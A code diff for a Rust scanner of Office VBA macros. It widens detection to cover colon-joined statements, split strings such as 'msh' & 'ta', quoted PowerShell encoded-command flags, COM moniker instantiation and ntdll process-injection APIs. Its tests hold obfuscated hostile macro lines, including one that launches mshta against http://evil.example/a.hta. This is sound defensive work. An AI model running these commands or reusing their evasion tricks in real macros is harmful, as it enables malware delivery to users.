@@ -32,14 +32,16 @@ impl Line {
     fn says(&self, word: &str) -> bool {
         self.words().any(|w| w == word)
     }
-    fn after(&self, word: &str) -> Option<&Token> {
-        let at = self
-            .tokens
+    fn after_all<'a>(&'a self, word: &'a str) -> impl Iterator<Item = &'a Token> + 'a {
+        self.tokens
             .iter()
-            .position(|t| matches!(t, Token::Word(w) if w == word))?;
-        self.tokens[at + 1..]
-            .iter()
-            .find(|t| **t != Token::Mark('('))
+            .enumerate()
+            .filter(move |(_, t)| matches!(t, Token::Word(w) if w == word))
+            .filter_map(|(at, _)| {
+                self.tokens[at + 1..]
+                    .iter()
+                    .find(|t| **t != Token::Mark('('))
+            })
     }
     /// Text in this line, lowercase, with pieces such as "pow" & "ershell" put back together.
     fn texts(&self) -> Vec<String> {
@@ -62,6 +64,7 @@ impl Line {
                     let text = at > 0 && matches!(self.tokens[at - 1], Token::Text(_));
                     text || (!beside && !out.is_empty())
                 }
+                Token::Mark('(') => joining,
                 _ => false,
             };
         }
@@ -82,7 +85,13 @@ fn lines(source: &str) -> Vec<Line> {
         };
         let (tokens, comment) = tokens(code);
         match out.last_mut().filter(|_| open) {
-            Some(last) => last.tokens.extend(tokens),
+            Some(last) => {
+                last.tokens.extend(tokens);
+                if last.text.len() < 4096 {
+                    last.text.push(' ');
+                    last.text.push_str(code);
+                }
+            }
             None => out.push(Line {
                 number,
                 tokens,
@@ -171,7 +180,7 @@ const DOWNLOADS: [&str; 7] = [
     "http://",
     "https://",
 ];
-const INJECTION: [&str; 8] = [
+const INJECTION: [&str; 13] = [
     "virtualalloc",
     "virtualallocex",
     "virtualprotect",
@@ -180,6 +189,11 @@ const INJECTION: [&str; 8] = [
     "queueuserapc",
     "ntmapviewofsection",
     "createthread",
+    "ntallocatevirtualmemory",
+    "ntprotectvirtualmemory",
+    "ntwritevirtualmemory",
+    "ntcreatethreadex",
+    "rtlcreateuserthread",
 ];
 const MISUSED: [&str; 9] = [
     "mshta",
@@ -245,6 +259,7 @@ fn names(text: &str, name: &str) -> bool {
 fn encoded(text: &str) -> bool {
     (names(text, "powershell") || names(text, "pwsh"))
         && text.split_whitespace().any(|w| {
+            let w = w.trim_matches(['"', '\'']);
             let w = w.split_once(':').map_or(w, |(flag, _)| flag);
             let Some(flag) = w.strip_prefix(['-', '/', '\u{2013}', '\u{2014}', '\u{2015}']) else {
                 return false;
@@ -259,14 +274,16 @@ pub fn spoken(source: &str) -> String {
     let mut out: Vec<String> = source.lines().map(comment_text).collect();
     for line in lines(source) {
         // CreateObject("Outlook.Application") names a program, not a website.
-        let program = ["createobject", "getobject"]
+        let programs: Vec<&str> = ["createobject", "getobject"]
             .iter()
-            .find_map(|w| match line.after(w) {
-                Some(Token::Text(t)) if !t.contains(['/', ':', '\\']) => Some(t.as_str()),
+            .flat_map(|w| line.after_all(w))
+            .filter_map(|t| match t {
+                Token::Text(t) if !t.contains(['/', ':', '\\']) => Some(t.as_str()),
                 _ => None,
-            });
+            })
+            .collect();
         for text in line.quoted(true) {
-            if program != Some(text.as_str()) {
+            if !programs.contains(&text.as_str()) {
                 if let Some(at) = out.get_mut((line.number as usize).saturating_sub(1)) {
                     *at += &format!(" \"{text}\"");
                 }
@@ -294,23 +311,25 @@ pub fn review(source: &str) -> Vec<Finding> {
     for line in lines(source) {
         let at = line.number;
         for word in ["sub", "function"] {
-            let Some(Token::Word(name)) = line.after(word) else {
-                continue;
-            };
-            if AUTORUN.contains(&name.as_str()) || DRAWN.iter().any(|d| name.ends_with(d)) {
-                found.add(
-                    "macro-autorun",
-                    Medium,
-                    format!(
-                        "Can run by itself, without anyone choosing it: {}",
-                        line.written(name)
-                    ),
-                    at,
-                );
+            for token in line.after_all(word) {
+                let Token::Word(name) = token else {
+                    continue;
+                };
+                if AUTORUN.contains(&name.as_str()) || DRAWN.iter().any(|d| name.ends_with(d)) {
+                    found.add(
+                        "macro-autorun",
+                        Medium,
+                        format!(
+                            "Can run by itself, without anyone choosing it: {}",
+                            line.written(name)
+                        ),
+                        at,
+                    );
+                }
             }
         }
         if line.says("declare") {
-            let library = line.after("lib").and_then(|t| match t {
+            let library = line.after_all("lib").find_map(|t| match t {
                 Token::Text(t) => Some(t.as_str()),
                 _ => None,
             });
@@ -380,9 +399,12 @@ pub fn review(source: &str) -> Vec<Finding> {
                     );
                 }
             }
+            let mut words = text.split_whitespace();
+            let first = words.next().map(|w| w.trim_matches(['"', '\'']));
+            let has_args = words.next().is_some();
             if ["cmd", "cscript", "wscript", "schtasks"]
                 .iter()
-                .any(|t| names(&text, &format!("{t}.exe")) || text.starts_with(&format!("{t} ")))
+                .any(|t| names(&text, &format!("{t}.exe")) || (has_args && first == Some(*t)))
             {
                 run.get_or_insert(at);
                 found.add("macro-runs-program", Medium, "Starts a Windows command", at);
@@ -532,14 +554,24 @@ pub fn review(source: &str) -> Vec<Finding> {
             found.add("macro-files", Medium, "Creates or changes a file", at);
         }
         for word in ["createobject", "getobject"] {
-            // CreateObject("Scripting.Dictionary") can be read. CreateObject(x) can't.
-            if matches!(line.after(word), Some(Token::Word(_))) {
-                found.add(
-                    "macro-dynamic-code",
-                    Medium,
-                    "Uses another program, but works out which one as it runs",
-                    at,
-                );
+            // CreateObject("Scripting.Dictionary") can be read. CreateObject(x) or moniker CLSID/scriptlet instantiation can't.
+            for token in line.after_all(word) {
+                let dynamic = match token {
+                    Token::Word(_) => true,
+                    Token::Text(t) => {
+                        let lower = t.trim_start().to_ascii_lowercase();
+                        lower.starts_with("new:") || lower.starts_with("script:")
+                    }
+                    _ => false,
+                };
+                if dynamic {
+                    found.add(
+                        "macro-dynamic-code",
+                        Medium,
+                        "Uses another program, but works out which one as it runs",
+                        at,
+                    );
+                }
             }
         }
         let letters = line
@@ -731,6 +763,9 @@ mod tests {
             "Shell \"powershell -e:SQBFAFgA\"",
             "Shell \"powershell \u{2013}enc SQBFAFgA\"",
             "Shell \"powershell /EncodedCommand SQBFAFgA\"",
+            "Shell \"powershell \"\"-enc\"\" SQBFAFgA\"",
+            "Shell \"powershell '-e:SQBFAFgA'\"",
+            "Shell \"power\" & (\"shell -enc SQBFAFgA\")",
         ] {
             assert!(blocks(source), "{source}");
         }
@@ -741,6 +776,29 @@ mod tests {
         ] {
             assert!(!blocks(safe), "{safe}");
         }
+    }
+    #[test]
+    fn obfuscated_concatenation_colons_monikers_and_ntdll_apis_are_caught() {
+        assert!(blocks("Shell \"msh\" & (\"ta http://evil.example/a.hta\")"));
+        assert!(blocks(
+            "Declare PtrSafe Function NtAllocateVirtualMemory Lib \"ntdll\" () As Long"
+        ));
+        assert!(found("Sub Safe(): End Sub: Sub AutoOpen()")
+            .iter()
+            .any(|(r, _, _)| r == "macro-autorun"));
+        assert!(found(
+            "Set a = CreateObject(\"Scripting.Dictionary\"): Set b = CreateObject(evil)"
+        )
+        .iter()
+        .any(|(r, _, _)| r == "macro-dynamic-code"));
+        assert!(
+            found("Set o = GetObject(\"new:72C24DD5-D70A-438B-8A42-98424B88AFB8\")")
+                .iter()
+                .any(|(r, _, _)| r == "macro-dynamic-code")
+        );
+        assert!(found("Shell \"  \"\"cmd\"\" /c whoami\"")
+            .iter()
+            .any(|(r, _, _)| r == "macro-runs-program"));
     }
     #[test]
     fn only_words_in_quotation_marks_can_be_addresses() {
